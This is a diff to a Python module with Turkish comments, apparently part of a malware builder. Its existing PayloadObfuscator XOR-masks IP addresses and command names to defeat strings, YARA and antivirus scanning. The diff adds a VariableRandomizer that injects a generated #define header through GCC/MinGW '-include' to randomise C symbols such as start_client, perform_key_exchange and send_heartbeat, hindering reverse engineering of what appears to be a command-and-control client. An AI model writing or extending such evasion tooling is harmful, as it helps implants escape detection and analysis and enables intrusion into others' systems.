@@ -7,8 +7,11 @@ IP adreslerini veya komut isimlerini XOR şifrelemesi ve bayt dizileriyle maskel
 statik analizi (strings, YARA, AV motorları) zorlaştırır.
 """
 
-from typing import List, Tuple
+from datetime import datetime
+import random
 import secrets
+import string
+from typing import Dict, List, Optional, Tuple
 
 
 class PayloadObfuscator:
@@ -75,3 +78,70 @@ class PayloadObfuscator:
             k = secrets.randbelow(255)
             if k not in (0, 255):
                 return k
+
+
+class VariableRandomizer:
+    """
+    C kaynak kodundaki fonksiyon ve sembol isimlerini rastgele isimlerle
+    değiştirerek statik analizi ve tersine mühendisliği zorlaştıran sınıf (V2-2.5.2).
+    Kaynak kodunu doğrudan değiştirmek yerine -include ile #define eşleştirmeleri enjekte eder.
+    """
+
+    # Randomize edilecek güvenli sembol listesi
+    TARGET_SYMBOLS = [
+        "start_client",
+        "perform_key_exchange",
+        "send_heartbeat",
+        "crypto_ctx",
+        "crypto_ctx_t",
+        "net_conn_t",
+    ]
+
+    def __init__(self, prefix: str = "_r"):
+        """
+        :param prefix: Rastgele oluşturulacak sembollerin C geçerli öneki (varsayılan: '_r')
+        """
+        self.prefix = prefix
+        self._mapping: Dict[str, str] = {}
+
+    def _generate_random_name(self, length: int = 8) -> str:
+        """
+        Rastgele C diline uygun sembol ismi üretir (örn: '_rX9kL2pQ').
+        """
+        chars = string.ascii_letters + string.digits
+        return self.prefix + "".join(random.choices(chars, k=length))
+
+    def build_rename_header(self, symbols: Optional[List[str]] = None) -> str:
+        """
+        #define tabanlı sembol değiştirme başlık dosyasını (renames.h) üretir.
+        Örnek Çıktı:
+            #define start_client _rAk7xQ2m
+            #define send_heartbeat _rBn3pL9w
+        """
+        targets = symbols or self.TARGET_SYMBOLS
+        lines = [
+            "/* Rric00 Otomatik Üretilmiş Sembol Randomizasyon Başlığı (renames.h) */",
+            "/* Bu başlık derleme sırasında GCC/MinGW'ye '-include' ile enjekte edilir */",
+            f"/* Üretim zamanı: {datetime.now().isoformat()} */",
+            "#ifndef _RRIC00_RENAMES_H",
+            "#define _RRIC00_RENAMES_H",
+            "",
+        ]
+
+        for sym in targets:
+            new_name = self._generate_random_name()
+            self._mapping[sym] = new_name
+            lines.append(f"#define {sym} {new_name}")
+
+        lines.extend(["", "#endif /* _RRIC00_RENAMES_H */", ""])
+        return "\n".join(lines)
+
+    def get_compiler_flag(self, header_path: str) -> str:
+        """Derleyiciye geçirilecek -include bayrağını üretir."""
+        return f"-include {header_path}"
+
+    @property
+    def mapping(self) -> Dict[str, str]:
+        """Orijinal -> Randomize isim eşleşmesini döndürür."""
+        return dict(self._mapping)
+
